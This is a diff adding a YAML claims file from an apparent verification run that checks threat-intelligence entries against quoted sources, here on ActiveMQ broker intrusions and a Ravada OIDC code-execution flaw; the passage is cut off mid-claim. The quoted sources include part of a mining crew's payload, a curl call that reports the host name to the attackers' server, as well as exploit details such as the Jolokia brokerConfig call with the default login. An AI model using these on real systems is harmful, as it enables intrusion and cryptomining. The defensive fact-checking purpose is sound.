@@ -1,0 +1,621 @@
+# run_id: 2026-12-31T0355Z-intel
+# claims: 495
+# by_kind: {"change-line": 15, "cited": 171, "covered": 33, "derived": 47, "frontmatter": 201, "record-summary": 10, "registry": 4, "uncited": 14}
+# base: 0a54ccab45c2fc1658d5dd68a29500d2a53afa97
+# iteration: 2
+# role: post-fix
+# in_scope: 489
+# why: {"changed": 214, "class-sweep": 101, "random-sample": 2, "remediated-entry": 172}
+# defect_classes: actions,attribution,count,cvss,date,exploitation,fix,modality,revision,scope,uncited,version
+# cached_pages: 170/183
+# shard: 1/8
+# in_shard: 61
+# entries: 5
+claims:
+  - claim_id: "57b2556db1"
+    entry: 2026-12-29/cve-2026-149118-apache-activemq-classic-websocket
+    surface: "headline"
+    kind: frontmatter
+    text: "ActiveMQ brokers under active intrusion: patch, change default logins and keep Jolokia closed"
+    tags: [fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …ights](https://insights.lupovis.io/cve/CVE-2026-34197). ## What to do - **Patch** to ActiveMQ Classic 5.19.13 or 6.4.1. That covers CVE-2026-149118 as well as CVE-2026-34197 and its bypass. - **Change the console login** and keep `/admin` and `/api/jolokia/` off the internet. Remove the WS and WSS transport connectors from `activemq.xml` if nothing uses them…"
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: …ould reach the application server over the internal network only. - **HaloPSA**: 2.250.115 (stable) or 2.264.9 (beta) or later for self-hosted servers. - **ActiveMQ Classic**: 5.19.13 or 6.4.1, change `admin:admin`, keep `/api/jolokia/` off the internet and remove unused WS/WSS connectors. ### Hunt on Linux \\# miner directories and files ls -la /tmp/.vsync-\\…"
+  - claim_id: "09bd8e066c"
+    surface: "sourcing_note"
+    kind: frontmatter
+    text: "Apache states the flaws; the intrusions and the mining crew rest on files and logs Lupovis took from the attackers' servers."
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: …turned the PaperCut and Halo2Shell flaws into mining routes within a day Active Campaign Detected Across the Sensor Fleet Published: 29 December 2026 By: Xavier Bellekens Severity: Critical See how Lupovis ranks products at risk and tracks the tactics attackers use. [Preview Insights](https://insights.lupovis.io/threat-led-def) At **11:51:06 UTC on 29 Decemb…"
+  - claim_id: "9c984a8db7"
+    surface: "summary"
+    kind: frontmatter
+    text: "An unauthenticated attacker who reaches an enabled WebSocket connector of ActiveMQ Classic may run code on the broker. One intrusion used the older Jolokia flaw with the default login; which flaw a mining crew used on 19 brokers is unknown. Upgrade to 5.19.13 or 6.4.1."
+    tags: [version, modality, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html :: …**Apache ActiveMQ Classic** message broker can allow an attacker to run code without logging in on any installation that keeps a WebSocket connector enabled and reachable. The fixed releases, 5.19.13 and 6.4.1, were already out when Apache disclosed the flaw over the weekend, alongside 11 advisories for Apache Airflow provider packages. The vulnerability, t…"
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …* (27 December 2026): the WebSocket transport passes an unrecognised subprotocol name on to the transport factory, so a `vm://` URI with a `brokerConfig` parameter reaches the same loader with no login at all. Only brokers with a WS or WSS connector enabled are exposed. Fixed in 5.19.13 and 6.4.1 ([Apache security page](https://activemq.apache.org/components…"
+  - claim_id: "27f30274cd"
+    surface: "actions[0]"
+    kind: frontmatter
+    text: "Upgrade ActiveMQ Classic to 5.19.13 or 6.4.1; until then remove the ws and wss transport connectors or block their ports from untrusted networks, and change any default console login."
+    tags: [version, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: …later for self-hosted servers. - **ActiveMQ Classic**: 5.19.13 or 6.4.1, change `admin:admin`, keep `/api/jolokia/` off the internet and remove unused WS/WSS connectors. ### Hunt on Linux \\# miner directories and files ls -la /tmp/.vsync-\\* /var/lib/.sysd-\\* 2>/dev/null find / -xdev \\( -name 'p2s\\_kdev\\*' -o -name 'kdevw.sh' \\ -o -name '.wsingle' \\) 2>/dev/…"
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: same passage as claim 57b2556db1"
+  - claim_id: "a5f7b9c616"
+    surface: "actions[1]"
+    kind: frontmatter
+    text: "Keep /admin and /api/jolokia/ off untrusted networks, and search activemq.log for network connectors with vm:// and brokerConfig=xbean, and the broker JVM for spawned shells."
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: same passage as claim 57b2556db1"
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …. - **Hunt the broker**: Jolokia POSTs whose body contains `addNetworkConnector` or `removeNetworkConnector`; network connectors in `activemq.log` with `vm://` and `brokerConfig=xbean:`; outbound HTTP from the broker JVM fetching an XML file; the broker's Java process starting `bash`. - **Hunt the database**: `COPY ... TO PROGRAM` in PostgreSQL logs (log sta…"
+  - claim_id: "feffccfab3"
+    surface: "cves[CVE-2026-34197]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-34197\", \"cvss\": null, \"status\": [\"exploited\", \"patch-available\", \"cisa-kev\"], \"affected\": \"before 5.19.4 and 6.0.0 before 6.2.3\", \"fixed\": \"5.19.4; 6.2.3\", \"auth\": \"post-auth\", \"vector\": \"zero-click\"}"
+    tags: [version, cvss, exploitation, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …s with `admin:admin`. Fixed in 5.19.4 and 6.2.3 ([Apache advisory](https://activemq.apache.org/security-advisories.data/CVE-2026-34197-announcement.txt)), and a later bypass of that fix is tracked as [CVE-2026-45505](https://www.rapid7.com/db/vulnerabilities/cve-2026-45505/). - **[CVE-2026-149118](https://insights.lupovis.io/cve/CVE-2026-149118)** (27 Decemb…"
+      - "https://security-tracker.debian.org/tracker/CVE-2026-34197 :: …ed to upgrade to version 5.19.4 or 6.2.3, which fixes the issue | | **Source** | [CVE](https://www.cve.org/CVERecord?id=CVE-2026-34197) (at [NVD](https://nvd.nist.gov/vuln/detail/CVE-2026-34197); [CERT](https://www.kb.cert.org/vuls/byid?searchview=&query=CVE-2026-34197), [ENISA](https://euvd.enisa.europa.eu/vulnerability/CVE-2026-34197), [LWN](https://lwn.ne…"
+  - claim_id: "026c304c16"
+    surface: "cves[CVE-2026-149112]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-149112\", \"cvss\": null, \"status\": [\"patch-available\"], \"affected\": \"before 5.19.13 and 6.0.0 before 6.4.1, with LDAP login and a missing or empty userSearchMatching\", \"fixed\": \"5.19.13; 6.4.1\", \"auth\": \"pre-auth\", \"vector\": \"zero-click\"}"
+    tags: [version, cvss, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-149112-announcement.txt :: …/activemq.apache.org/ https://lists.apache.org/thread/3dlfkvbkwwzq0c0q7lg5q0dhkp1cw38c https://www.cve.org/CVERecord?id=CVE-2026-149112…"
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-149112-announcement.txt :: …0.0 before 6.4.1 - Apache ActiveMQ All before 5.19.13 - Apache ActiveMQ All 6.0.0 before 6.4.1 - Apache ActiveMQ before 5.19.13 - Apache ActiveMQ 6.0.0 before 6.4.1 Description: Apache ActiveMQ may accept unauthenticated clients when a broker uses LDAPLoginModule or EncryptableLDAPLoginModule with a missing or empty userSearchMatching setting. The login modu…"
+  - claim_id: "cdac3cc02f"
+    surface: "cves[CVE-2026-154292]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-154292\", \"cvss\": null, \"status\": [\"patch-available\"], \"affected\": \"before 5.19.13 and 6.4.0, blocking TLS transports\", \"fixed\": \"5.19.13; 6.4.1\", \"auth\": \"pre-auth\", \"vector\": \"zero-click\"}"
+    tags: [version, cvss, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-154292-announcement.txt :: …/activemq.apache.org/ https://lists.apache.org/thread/3vqfkrjwhfzcnvz6jwd27cjlqm0xk086 https://www.cve.org/CVERecord?id=CVE-2026-154292…"
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-154292-announcement.txt :: ….19.13; Apache ActiveMQ: from 6.4.0 before 6.4.1, before 5.19.13. Users are recommended to upgrade to version 6.4.1, or 5.19.13, which fixes this issue. References: https://activemq.apache.org/ https://lists.apache.org/thread/3vqfkrjwhfzcnvz6jwd27cjlqm0xk086 https://www.cve.org/CVERecord?id=CVE-2026-154292…"
+  - claim_id: "cbbab729fa"
+    surface: "rating"
+    kind: frontmatter
+    text: "{\"classification\": {\"credibility\": 1, \"reliability\": \"A\"}, \"event_date\": \"2026-12-27\", \"priority\": \"high\", \"techniques\": [\"T1190\", \"T1078.001\", \"T1059.004\", \"T1496\"], \"verification\": \"multi-source\"}"
+    tags: [date]
+    why: changed
+    fetch: cache
+  - claim_id: "1c8d136d4a"
+    surface: "body"
+    kind: cited
+    text: "A mining crew ran its payload on 19 brokers on 29 December; Lupovis does not know which of the two flaws it used on each ("
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118", "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s"]
+    tags: [date, count]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: ….rapid7.com/db/vulnerabilities/cve-2026-45505/). - **[CVE-2026-149118](https://insights.lupovis.io/cve/CVE-2026-149118)** (27 December 2026): the WebSocket transport passes an unrecognised subprotocol name on to the transport factory, so a `vm://` URI with a `brokerConfig` parameter reaches the same loader with no login at all. Only brokers with a WS or WSS…"
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: …host names. The file was fetched 335 times that hour. We do not know which of the two bugs the crew used against each broker; the payload works with both. Look closely at `${{N}}`. It is a leftover from a Python template, where doubled braces stand for one. In bash it is a \"bad substitution\", and `bash -c` stops right there. In the copy we obtained the brok…"
+  - claim_id: "148f1569df"
+    surface: "body"
+    kind: cited
+    text: "**Exposure:** for CVE-2026-34197, any broker before 5.19.4 or 6.2.3 whose console or `/api/jolokia/` is reachable and accepts the default or a stolen login ("
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118"]
+    tags: [version]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …//x?brokerConfig=xbean:http://...)` makes the broker download and instantiate a Spring XML file. It needs a login, but ActiveMQ ships with `admin:admin`. Fixed in 5.19.4 and 6.2.3 ([Apache advisory](https://activemq.apache.org/security-advisories.data/CVE-2026-34197-announcement.txt)), and a later bypass of that fix is tracked as [CVE-2026-45505](https://www…"
+  - claim_id: "abdd89ec38"
+    surface: "body"
+    kind: cited
+    text: "Firewall or proxy logs: connections to the WebSocket ports (61614 in the shipped configuration,"
+    urls: ["https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html"]
+    tags: [fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html :: …ross all interfaces. In 5.19.7 and 6.2.6 the same line is commented out, under a note that the extra transports are off by default to reduce the attack surface, and the files shipped with 5.19.12 and 6.4.0 keep it off. An administrator who kept a configuration file from those releases through later upgrades can still have the connector enabled, regardless of…"
+  - claim_id: "8956adc174"
+    surface: "body"
+    kind: cited
+    text: "Broker and web logs: Jolokia POSTs with `addNetworkConnector`, `activemq.log` connectors with `vm://` and `brokerConfig=xbean:` ("
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118"]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: same passage as claim a5f7b9c616"
+  - claim_id: "da49015a69"
+    surface: "body"
+    kind: cited
+    text: "Process creation: it starting `bash` ("
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118"]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …nnectors in `activemq.log` with `vm://` and `brokerConfig=xbean:`; outbound HTTP from the broker JVM fetching an XML file; the broker's Java process starting `bash`. - **Hunt the database**: `COPY ... TO PROGRAM` in PostgreSQL logs (log statements for superusers), new logins from the broker's container address, and any change to password properties in `alf_n…"
+  - claim_id: "083a58fb12"
+    surface: "body"
+    kind: cited
+    text: "As of 31 December Debian lists its bookworm and trixie ActiveMQ packages, security builds included, as vulnerable to both flaws ("
+    urls: ["https://security-tracker.debian.org/tracker/CVE-2026-149118", "https://security-tracker.debian.org/tracker/CVE-2026-34197"]
+    tags: [date]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://security-tracker.debian.org/tracker/CVE-2026-149118 :: …Version | Status | | activemq (PTS) | bookworm, bookworm (security) | 5.17.2+dfsg-2+deb12u1 | vulnerable | | trixie | 5.17.6+dfsg-2 | vulnerable | | trixie (security) | 5.17.6+dfsg-2+deb13u1 | vulnerable | | sid | 5.19.13+dfsg-1 | fixed | | activemq | source | (unstable) | 5.19.13+dfsg-1 |…"
+      - "https://security-tracker.debian.org/tracker/CVE-2026-34197 :: …e=Issues&q=%22CVE-2026-34197%22), [web search](https://duckduckgo.com/html?q=%22CVE-2026-34197%22), [more](https://oss-security.openwall.org/wiki/vendors)) | | **Debian Bugs** | [1136024](https://bugs.debian.org/cgi-bin/bugreport.cgi?bug=1136024) | The table below lists information on source packages. The information below is based on the following data on f…"
+  - claim_id: "2fc1054915"
+    surface: "body"
+    kind: covered
+    text: "Lupovis saw an operator it assesses to be an AI agent use the older Jolokia flaw CVE-2026-34197, with the shipped default login, on 26 December."
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118", "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s"]
+    tags: [date, modality, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …atch came from. The operator saved a console error page from the victim broker, Jetty 9.4.53 asking for a login, and called its workspace `w35_3210`, the number that also names both payload files. ### 2. One Jolokia call The exploit, `amq_jolokia_rce.py`, is under 40 lines. It sends the shipped `admin:admin` login, removes any existing connector called `NC`…"
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: …9118](https://insights.lupovis.io/cve/CVE-2026-149118). The same broker trick is now in this crew's kit. `amq.xml` is a Spring bean file that a broker loads when it is handed a `brokerConfig=xbean:` URI, either through the Jolokia API with the default `admin:admin` login (CVE-2026-34197) or through the WebSocket transport with no login (CVE-2026-149118). The…"
+  - claim_id: "1864d06a83"
+    surface: "body"
+    kind: derived
+    text: "For CVE-2026-149118, 5.14.0 before 5.19.13 and 6.0.0 before 6.4.1, only where a WS or WSS connector is enabled and reachable."
+    urls: ["https://activemq.apache.org/security-advisories.data/CVE-2026-149118-announcement.txt"]
+    tags: [version, scope]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-149118-announcement.txt :: …ation. A WS or WSS connector must be enabled and reachable to be exploitable; WebSocket transport is disabled by default in the standard broker configuration. This issue affects Apache ActiveMQ HTTP: from 5.14.0 before 5.19.13, from 6.0.0 before 6.4.1; Apache ActiveMQ Broker: from 5.14.0 before 5.19.13, from 6.0.0 before 6.4.1; Apache ActiveMQ All: from 5.14…"
+      - "https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html :: …disclosed the flaw over the weekend, alongside 11 advisories for Apache Airflow provider packages. The vulnerability, tracked as **CVE-2026-149118**, affects versions 5.14.0 through 5.19.12 and 6.0.0 through 6.4.0. The project rates it critical, and the CVE record carries no CVSS score yet. A crafted connection request can make the broker load configuration…"
+  - claim_id: "e3809af7f0"
+    surface: "body"
+    kind: derived
+    text: "**Detection:**"
+    urls: ["https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html"]
+    why: remediated-entry
+    fetch: cache
+  - claim_id: "80185bc61f"
+    surface: "body"
+    kind: derived
+    text: "from outside the expected client networks."
+    urls: ["https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html", "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118"]
+    why: remediated-entry
+    fetch: cache
+  - claim_id: "0ba3874fe6"
+    surface: "body"
+    kind: derived
+    text: "Proxy logs: the broker's Java process fetching XML."
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118"]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: same passage as claim da49015a69"
+  - claim_id: "fb3ea5cc93"
+    surface: "section 2026-12-31T04:46:04Z"
+    kind: cited
+    text: "Lupovis reports intrusions into ActiveMQ brokers: an operator it assesses to be an AI agent used CVE-2026-34197 with the default login and moved from the broker into an Alfresco database, and a mining crew ran its payload on 19 brokers, by a flaw Lupovis could not determine ("
+    urls: ["https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118", "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s"]
+    tags: [modality]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/activemq-ai-agent-alfresco-before-cve-2026-149118 :: …one, check the console password, because the older route still works and is still being used. Our sensors have recorded the full CVE-2026-34197 request, with a `brokerConfig` payload, since September, and we track both CVEs on [Lupovis Insights](https://insights.lupovis.io/cve/CVE-2026-34197). ## What to do - **Patch** to ActiveMQ Classic 5.19.13 or 6.4.1.…"
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: same passage as claim 2fc1054915"
+  - claim_id: "19b2267898"
+    surface: "section 2026-12-31T04:46:04Z"
+    kind: cited
+    text: "The same releases also fix an LDAP login bypass, CVE-2026-149112 ("
+    urls: ["https://activemq.apache.org/security-advisories.data/CVE-2026-149112-announcement.txt"]
+    tags: [fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-149112-announcement.txt :: …ulness Security Team (finder) References: https://activemq.apache.org/ https://lists.apache.org/thread/3dlfkvbkwwzq0c0q7lg5q0dhkp1cw38c https://www.cve.org/CVERecord?id=CVE-2026-149112…"
+  - claim_id: "c160d32540"
+    surface: "section 2026-12-31T04:46:04Z"
+    kind: cited
+    text: "), and a client-certificate bypass, CVE-2026-154292 ("
+    urls: ["https://activemq.apache.org/security-advisories.data/CVE-2026-154292-announcement.txt"]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://activemq.apache.org/security-advisories.data/CVE-2026-154292-announcement.txt :: ….13, which fixes this issue. References: https://activemq.apache.org/ https://lists.apache.org/thread/3vqfkrjwhfzcnvz6jwd27cjlqm0xk086 https://www.cve.org/CVERecord?id=CVE-2026-154292…"
+  - claim_id: "d70f7156dc"
+    surface: "record 2026-12-31T04:46:04Z"
+    kind: change-line
+    text: "Intrusions hit ActiveMQ brokers: change default logins, block Jolokia and unused WS/WSS connectors, and search for vm:// connectors."
+    why: changed
+    fetch: cache
+    passages:
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: same passage as claim 27f30274cd"
+      - "https://security-tracker.debian.org/tracker/CVE-2026-34197 :: …-HTTP bridge at /api/jolokia/ on the web console. The default Jolokia access policy permits exec operations on all ActiveMQ MBeans (org.apache.activemq:\\*), including BrokerService.addNetworkConnector(String) and BrokerService.addConnector(String). An authenticated attacker can invoke these operations with a crafted discovery URI that triggers the VM transpo…"
+  - claim_id: "23a092d089"
+    surface: "record 2026-12-31T04:46:04Z"
+    kind: record-summary
+    text: "Lupovis reports intrusions into ActiveMQ brokers: an operator it assesses to be an AI agent used CVE-2026-34197 with the default login and moved into an Alfresco database, and a mining crew ran its payload on 19 brokers, by a flaw Lupovis could not determine. Apache also fixed two authentication bypasses, CVE-2026-149112 and CVE-2026-154292, in the same releases."
+    tags: [count, modality, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/12/critical-apache-activemq-flaw-allows.html :: …Searches by The Hacker News found no public reports of attacks exploiting the flaw, and CISA's Known Exploited Vulnerabilities catalog had no entry for it as of today. ActiveMQ has been a target before. An [earlier ActiveMQ flaw](https://thehackernews.com/2026/04/apache-activemq-cve-2026-34197-added-to.html) was added to that catalog on April 17, amid activ…"
+      - "https://www.lupovis.io/blog/papercut-halo2shell-monero-crew-p2s :: …Spring bean file that a broker loads when it is handed a `brokerConfig=xbean:` URI, either through the Jolokia API with the default `admin:admin` login (CVE-2026-34197) or through the WebSocket transport with no login (CVE-2026-149118). The bean is a `java.lang.ProcessBuilder` that runs: ``` curl -s http://164.52.193[.]95:7001/amq-hit-$(hostname)-$(id -u) T=…"
+  - claim_id: "aa82143162"
+    entry: 2026-12-31/cve-2026-162564-upc-ravada-unauthenticated-code-execution
+    surface: "title"
+    kind: frontmatter
+    text: "CVE-2026-162564: UPC Ravada unauthenticated code execution through trusted OIDC headers (9.8)"
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: {\"id\": 182, \"title\": \"UPC Ravada login_openid Forged OIDC Headers and Language Eval Injection\", \"discovered_date\": \"2026-11-24\", \"published_date\": \"2026-11-24\", \"ocd_published_date\": \"2026-12-30\", \"criticity\": \"high\", \"cve\": \"CVE-2026-162564\", \"cwe\": \"[\\\"CWE-95 Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection')\\\",\\\"CWE-290…"
+      - "https://github.com/UPC/ravada/issues/2378 :: …he Ravada process (root in my test container). The `language` column is `char(40)`, so the payload has to stay under 40 chars. The payload above is 33. **Expected behavior** The app should reject unauthenticated OIDC headers, not execute code from a language value, and validate `language` against a fixed list before calling `languages()`. **Server** - OS: Ub…"
+  - claim_id: "2d00e96cb1"
+    surface: "headline"
+    kind: frontmatter
+    text: "Ravada VDI broker: forged OIDC headers lead to code execution without a login, fixed in 2.4.8"
+    tags: [version, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …nticated Remote Code Execution\"}, {\"url\": \"https://github.com/UPC/ravada/releases/tag/v2.4.8\", \"title\": \"2.4.8\"}], \"credit\": \"Ossama AIT-EL MOUDDENE from Orange Cyberdefense France Ethical Hacking Team\", \"description\": \"UPC Ravada contains an unauthenticated remote code execution vulnerability in the rvd_front web frontend. The /login_openid endpoint trusts…"
+      - "https://github.com/UPC/ravada/issues/2378 :: …chars. The payload above is 33. **Expected behavior** The app should reject unauthenticated OIDC headers, not execute code from a language value, and validate `language` against a fixed list before calling `languages()`. **Server** - OS: Ubuntu 18.04 Docker - Ravada: master, commit [`e8a8c80`](https://github.com/UPC/ravada/commit/e8a8c80ef27b60c1f3102b8f27e0…"
+  - claim_id: "aa0e6af745"
+    surface: "sourcing_note"
+    kind: frontmatter
+    text: "The Orange Cyberdefense advisory and the project issue come from the same reporting researcher; the 2.4.8 release is the vendor fix."
+    tags: [version, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …ld\": false, \"ocd_id\": null, \"references\": [{\"url\": \"https://github.com/UPC/ravada/issues/2378\", \"title\": \"Ravada unauthenticated Remote Code Execution\"}, {\"url\": \"https://github.com/UPC/ravada/releases/tag/v2.4.8\", \"title\": \"2.4.8\"}], \"credit\": \"Ossama AIT-EL MOUDDENE from Orange Cyberdefense France Ethical Hacking Team\", \"description\": \"UPC Ravada contains…"
+      - "https://github.com/UPC/ravada/issues/2378 :: …age)` triggers the eval ## Activity 1. added a commit that references this issueon Dec 14, 2026 2. Hello, Thanks for the fix. i will mention the CERT of Orangecyberdefense to assign a CVE for this, to simplify tracking & communication. [@certocd](https://github.com/certocd) Thanks. wip: verify language setting wip: install jwt package for testing wip: requir…"
+  - claim_id: "7ac3185aee"
+    surface: "summary"
+    kind: frontmatter
+    text: "Ravada 2.4.7 and earlier trust OIDC headers sent by any client, so an unauthenticated attacker can log in and run operating system commands (CVE-2026-162564)."
+    tags: [version]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …an unauthenticated remote code execution vulnerability in the rvd_front web frontend. The /login_openid endpoint trusts client-supplied OIDC_CLAIM_preferred_username and OIDC_CLAIM_at_hash HTTP request headers without validating an OpenID Connect token, allowing a remote attacker to obtain a session as an arbitrary existing user or, when automatic user creat…"
+      - "https://github.com/UPC/ravada/issues/2378 :: date_published: \"2026-11-24\" # JSON-LD datePublished ## Repository navigation ## Description # Security report | Ravada unauthenticated RCE **Describe the bug** Unauthenticated RCE on current master. `/login_openid` trusts the `OIDC_CLAIM_preferred_username` and `OIDC_CLAIM_at_hash` request headers without validating an OIDC token. It creates or authenticate…"
+  - claim_id: "70f8adecb9"
+    surface: "actions[0]"
+    kind: frontmatter
+    text: "Upgrade Ravada to 2.4.8; until then block the /login_openid path or strip client-supplied OIDC_CLAIM_ headers at the reverse proxy; this does not stop an account holder, only 2.4.8 does."
+    tags: [version, scope, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …it\": \"Ossama AIT-EL MOUDDENE from Orange Cyberdefense France Ethical Hacking Team\", \"description\": \"UPC Ravada contains an unauthenticated remote code execution vulnerability in the rvd_front web frontend. The /login_openid endpoint trusts client-supplied OIDC_CLAIM_preferred_username and OIDC_CLAIM_at_hash HTTP request headers without validating an OpenID C…"
+      - "https://github.com/UPC/ravada/issues/2378 :: …rowser needed **Additional context** Tested against a local instance, no existing account and no session secret needed. The session is issued by `/login_openid`. Relevant code: - `script/rvd_front:307` — `/login_openid` trusts `OIDC_CLAIM_*` headers - `script/rvd_front:237` — `/login_openid` matches the public `login` regex - `lib/Ravada/Auth/OpenID.pm:62` —…"
+  - claim_id: "40ee88b4f1"
+    surface: "cves[CVE-2026-162564]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-162564\", \"cvss\": \"9.8\", \"cvss_version\": \"3.1\", \"status\": [\"patch-available\", \"poc-public\"], \"affected\": \"2.4.7 and earlier\", \"fixed\": \"2.4.8\", \"auth\": \"pre-auth\", \"vector\": \"zero-click\"}"
+    tags: [version, cvss, exploitation, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …d_date\": \"2026-11-24\", \"published_date\": \"2026-11-24\", \"ocd_published_date\": \"2026-12-30\", \"criticity\": \"high\", \"cve\": \"CVE-2026-162564\", \"cwe\": \"[\\\"CWE-95 Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection')\\\",\\\"CWE-290 Authentication Bypass by Spoofing\\\"]\", \"impacts\": [\"dos\", \"ce\"], \"is_exploit_available\": false, \"is_explo…"
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …me\": \"UPC Ravada\", \"url\": \"https://github.com/UPC/ravada\", \"affected_versions\": \"[\\\"<= 2.4.7\\\"]\", \"fixed_versions\": \"[\\\"2.4.8\\\"]\"}]}…"
+  - claim_id: "60b317288c"
+    surface: "rating"
+    kind: frontmatter
+    text: "{\"classification\": {\"credibility\": 2, \"reliability\": \"B\"}, \"event_date\": \"2026-12-30\", \"priority\": \"notable\", \"techniques\": [\"T1190\", \"T1059\"], \"verification\": \"single-source\"}"
+    tags: [date]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: …Perl code and operating system commands with the privileges of the rvd_front process.\", \"created_at\": \"2026-12-30T15:21:06.357752Z\", \"updated_at\": \"2026-12-30T15:21:06.394359Z\", \"version\": 1, \"cvss_scores\": [{\"version\": \"v3.1\", \"vector_string\": \"CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H\", \"base_score\": \"9.8\", \"temporal_score\": null}, {\"version\": \"v4.0\", \"…"
+  - claim_id: "704aca31e7"
+    surface: "body"
+    kind: cited
+    text: "Its `/login_openid` endpoint takes the user name and token hash from client-supplied request headers without validating an OpenID Connect token, which gives a session for any user; a language value from that session then reaches a Perl string evaluation that runs operating system commands ("
+    urls: ["https://advisories.orangecyberdefense.com/api/advisories/182/"]
+    why: remediated-entry
+    fetch: fresh
+    passages:
+      - "https://advisories.orangecyberdefense.com/api/advisories/182/ :: same passage as claim 7ac3185aee"
+  - claim_id: "c0681af269"
+    surface: "body"
+    kind: cited
+    text: "A project issue with reproduction steps is public ("
+    urls: ["https://github.com/UPC/ravada/issues/2378"]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://github.com/UPC/ravada/issues/2378 :: …The session is issued by `/login_openid`. Relevant code: - `script/rvd_front:307` — `/login_openid` trusts `OIDC_CLAIM_*` headers - `script/rvd_front:237` — `/login_openid` matches the public `login` regex - `lib/Ravada/Auth/OpenID.pm:62` — `login_external` accepts the username without token validation - `lib/Ravada.pm:2872` — `auto_create_users` defaults to…"
+  - claim_id: "a2980e043e"
+    surface: "body"
+    kind: cited
